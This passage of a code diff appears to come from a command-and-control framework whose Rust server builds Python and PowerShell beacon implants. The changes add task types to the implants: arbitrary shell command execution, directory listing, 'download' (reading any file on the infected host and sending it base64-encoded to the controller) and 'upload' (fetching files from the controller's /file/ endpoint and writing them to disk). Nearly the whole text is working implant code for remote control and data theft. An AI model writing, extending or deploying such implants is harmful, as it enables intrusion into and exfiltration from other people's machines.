+        "X-Session-Token": SESSION_TOKEN,
+    }
     data = None
     if body is not None:
         headers["Content-Type"] = "application/json"
@@ -2517,27 +3020,122 @@ def check_in():
         "sleep_seconds": 5,
     })
 
-def execute(task):
-    payload = task.get("payload") if isinstance(task.get("payload"), dict) else {}
-    command = payload.get("command") or payload.get("cmd") or ""
-    if not command:
-        return {"task_id": str(task.get("id", "")), "status": "failed", "error": "task has no command"}
-    started = time.time()
-    if platform.system().lower() == "windows":
-        argv = ["powershell.exe", "-NoProfile", "-NonInteractive", "-Command", command]
-    else:
-        argv = ["/bin/sh", "-c", command]
-    completed = subprocess.run(argv, capture_output=True, text=True, timeout=300)
-    return {
-        "task_id": str(task.get("id", "")),
-        "status": "success" if completed.returncode == 0 else "failed",
-        "result": {
-            "stdout": completed.stdout[-200000:],
-            "stderr": completed.stderr[-200000:],
-            "returncode": completed.returncode,
+def fetch_file(file_id):
+    request = urllib.request.Request(
+        FILE_URL + urllib.parse.quote(str(file_id)),
+        headers={
+            "Authorization": "Bearer " + TOKEN,
+            "X-Session-Token": SESSION_TOKEN,
         },
-        "duration_ms": int((time.time() - started) * 1000),
-    }
+        method="GET",
+    )
+    with urllib.request.urlopen(request, timeout=30) as response:
+        payload = json.loads(response.read().decode("utf-8"))
+    return base64.b64decode(payload.get("file_data", ""))
+
+def task_id_of(task):
+    return str(task.get("task_id") or task.get("id") or "")
+
+def execute(task):
+    task_id = task_id_of(task)
+    task_type = str(task.get("task_type") or "shell").lower()
+    payload = task.get("payload") if isinstance(task.get("payload"), dict) else {}
+    started = time.time()
+    try:
+        if task_type in ("exec", "shell"):
+            command = payload.get("command") or payload.get("cmd") or ""
+            if not command:
+                raise ValueError("task has no command")
+            if platform.system().lower() == "windows":
+                argv = ["powershell.exe", "-NoProfile", "-NonInteractive", "-Command", command]
+            else:
+                argv = ["/bin/sh", "-c", command]
+            completed = subprocess.run(
+                argv,
+                cwd=payload.get("cwd") or None,
+                capture_output=True,
+                text=True,
+                timeout=int(payload.get("timeout", 300)),
+            )
+            return {
+                "task_id": task_id,
+                "status": "success" if completed.returncode == 0 else "failed",
+                "result": {
+                    "stdout": completed.stdout[-200000:],
+                    "stderr": completed.stderr[-200000:],
+                    "returncode": completed.returncode,
+                },
+                "duration_ms": int((time.time() - started) * 1000),
+            }
+        if task_type == "pwd":
+            return {
+                "task_id": task_id,
+                "status": "success",
+                "result": os.getcwd(),
+                "duration_ms": int((time.time() - started) * 1000),
+            }
+        if task_type == "ls":
+            target = payload.get("path") or "."
+            return {
+                "task_id": task_id,
+                "status": "success",
+                "result": "\n".join(sorted(os.listdir(target))),
+                "duration_ms": int((time.time() - started) * 1000),
+            }
+        if task_type == "download":
+            remote_path = payload.get("remote_path") or ""
+            if not remote_path:
+                raise ValueError("remote_path is empty")
+            with open(remote_path, "rb") as handle:
+                data = handle.read()
+            suffix = os.path.splitext(remote_path)[1] or ".bin"
+            return {
+                "task_id": task_id,
+                "status": "success",
+                "result": "downloaded %d bytes from %s" % (len(data), remote_path),
+                "blob_b64": base64.b64encode(data).decode("ascii"),
+                "blob_suffix": suffix,
+                "duration_ms": int((time.time() - started) * 1000),
+            }
+        if task_type == "upload":
+            remote_path = payload.get("remote_path") or ""
+            file_id = payload.get("file_id") or ""
+            if not remote_path or not file_id:
+                raise ValueError("remote_path or file_id is empty")
+            data = fetch_file(file_id)
+            parent = os.path.dirname(os.path.abspath(remote_path))
+            if parent:
+                os.makedirs(parent, exist_ok=True)
+            with open(remote_path, "wb") as handle:
+                handle.write(data)
+            return {
+                "task_id": task_id,
+                "status": "success",
+                "result": "uploaded %d bytes to %s" % (len(data), remote_path),
+                "duration_ms": int((time.time() - started) * 1000),
+            }
+        if task_type == "sleep":
+            return {
+                "task_id": task_id,
+                "status": "success",
+                "result": "sleep updated",
+                "duration_ms": int((time.time() - started) * 1000),
+            }
+        if task_type == "exit":
+            return {
+                "task_id": task_id,
+                "status": "success",
+                "result": "exiting",
+                "duration_ms": int((time.time() - started) * 1000),
+            }
+        raise ValueError("unsupported task type: " + task_type)
+    except Exception as error:
+        return {
+            "task_id": task_id,
+            "status": "failed",
+            "error": str(error),
+            "duration_ms": int((time.time() - started) * 1000),
+        }
 
 while True:
     try:
@@ -2566,6 +3164,7 @@ while True:
         .replace("__ENDPOINT__", &json_string(endpoint))
         .replace("__TASKS__", &json_string(tasks_url))
         .replace("__RESULT__", &json_string(result_url))
+        .replace("__FILE__", &json_string(file_url))
         .replace("__TOKEN__", &json_string(token))
         .replace("__USER_FALLBACK__", &json_string(&username))
         .replace("__PID__", &std::process::id().to_string())
@@ -2575,15 +3174,21 @@ fn powershell_beacon_script(
     endpoint: &str,
     tasks_url: &str,
     result_url: &str,
+    file_url: &str,
     token: &str,
 ) -> String {
     let template = r#"$ErrorActionPreference = 'Stop'
 $CheckIn = __ENDPOINT__
 $TasksUrl = __TASKS__
 $ResultUrl = __RESULT__
+$FileBase = __FILE__
 $Token = __TOKEN__
 $ImplantId = [guid]::NewGuid().ToString('N')
-$Headers = @{ Authorization = "Bearer $Token" }
+$SessionToken = [guid]::NewGuid().ToString('N')
+$Headers = @{
+    Authorization = "Bearer $Token"
+    'X-Session-Token' = $SessionToken
+}
 
 function Invoke-BeaconJson {
     param(
@@ -2607,19 +3212,55 @@ function Invoke-BeaconJson {
 function Invoke-BeaconTask {
     param([object]$Task)
     $Started = Get-Date
-    $TaskId = [string]$Task.id
-    $Command = ''
-    if ($null -ne $Task.payload -and $null -ne $Task.payload.command) {
-        $Command = [string]$Task.payload.command
-    }
-    if ([string]::IsNullOrWhiteSpace($Command)) {
-        return @{ task_id = $TaskId; status = 'failed'; error = 'task has no command' }
-    }
+    $TaskId = if ($null -ne $Task.task_id) { [string]$Task.task_id } else { [string]$Task.id }
+    $TaskType = if ($null -ne $Task.task_type) { ([string]$Task.task_type).ToLowerInvariant() } else { 'shell' }
     $Output = ''
     $ErrorOutput = ''
     try {
-        $Output = (& powershell.exe -NoProfile -NonInteractive -Command $Command 2>&1 | Out-String)
-        $ExitCode = $LASTEXITCODE
+        if ($TaskType -in @('exec', 'shell')) {
+            $Command = ''
+            if ($null -ne $Task.payload -and $null -ne $Task.payload.command) {
+                $Command = [string]$Task.payload.command
+            }
+            if ([string]::IsNullOrWhiteSpace($Command)) {
+                throw 'task has no command'
+            }
+            $Output = (& powershell.exe -NoProfile -NonInteractive -Command $Command 2>&1 | Out-String)
+            $ExitCode = $LASTEXITCODE
+        } elseif ($TaskType -eq 'pwd') {
+            $Output = (Get-Location).Path
+            $ExitCode = 0
+        } elseif ($TaskType -eq 'download') {
+            $RemotePath = [string]$Task.payload.remote_path
+            if ([string]::IsNullOrWhiteSpace($RemotePath)) { throw 'remote_path is empty' }
+            $Bytes = [IO.File]::ReadAllBytes($RemotePath)
+            $Suffix = [IO.Path]::GetExtension($RemotePath)
+            if ([string]::IsNullOrWhiteSpace($Suffix)) { $Suffix = '.bin' }
+            return @{
+                task_id = $TaskId
+                status = 'success'
+                result = "downloaded $($Bytes.Length) bytes from $RemotePath"
+                blob_b64 = [Convert]::ToBase64String($Bytes)
+                blob_suffix = $Suffix
+                duration_ms = [int]((Get-Date) - $Started).TotalMilliseconds
+            }
+        } elseif ($TaskType -eq 'upload') {
+            $RemotePath = [string]$Task.payload.remote_path
+            $FileId = [string]$Task.payload.file_id
+            if ([string]::IsNullOrWhiteSpace($RemotePath) -or [string]::IsNullOrWhiteSpace($FileId)) {
+                throw 'remote_path or file_id is empty'
+            }
+            $FileResponse = Invoke-RestMethod -Uri ($FileBase + [uri]::EscapeDataString($FileId)) -Headers $Headers -Method Get
+            $Bytes = [Convert]::FromBase64String([string]$FileResponse.file_data)
+            [IO.File]::WriteAllBytes($RemotePath, $Bytes)
+            $Output = "uploaded $($Bytes.Length) bytes to $RemotePath"
+            $ExitCode = 0
+        } elseif ($TaskType -in @('sleep', 'exit')) {
+            $Output = "$TaskType acknowledged"
+            $ExitCode = 0
+        } else {
+            throw "unsupported task type: $TaskType"
+        }
     } catch {
         $ErrorOutput = [string]$_
         $ExitCode = -1
@@ -2669,6 +3310,7 @@ while ($true) {
         .replace("__ENDPOINT__", &powershell_quote(endpoint))
         .replace("__TASKS__", &powershell_quote(tasks_url))
         .replace("__RESULT__", &powershell_quote(result_url))
+        .replace("__FILE__", &powershell_quote(file_url))
         .replace("__TOKEN__", &powershell_quote(token))
 }
 
@@ -2722,13 +3364,22 @@ async fn payload_build(
         "beacon_result_path",
         "/result",
     ))?;
+    let file_path = validate_route_path(&configured_path(
+        &config,
+        "beacon_file_path",
+        "/file/",
+    ))?;
     let endpoint = format!("{scheme}://{host}:{port}{checkin_path}");
     let tasks_url = format!("{scheme}://{host}:{port}{tasks_path}");
     let result_url = format!("{scheme}://{host}:{port}{result_path}");
+    let file_url = format!(
+        "{scheme}://{host}:{port}{}/",
+        file_path.trim_end_matches('/')
+    );
     let artifact = if target_os == "windows" {
-        powershell_beacon_script(&endpoint, &tasks_url, &result_url, &token)
+        powershell_beacon_script(&endpoint, &tasks_url, &result_url, &file_url, &token)
     } else {
-        python_beacon_script(&endpoint, &tasks_url, &result_url, &token)
+        python_beacon_script(&endpoint, &tasks_url, &result_url, &file_url, &token)
     };
     let directory = payload_dir(&state);
     tokio::fs::create_dir_all(&directory)
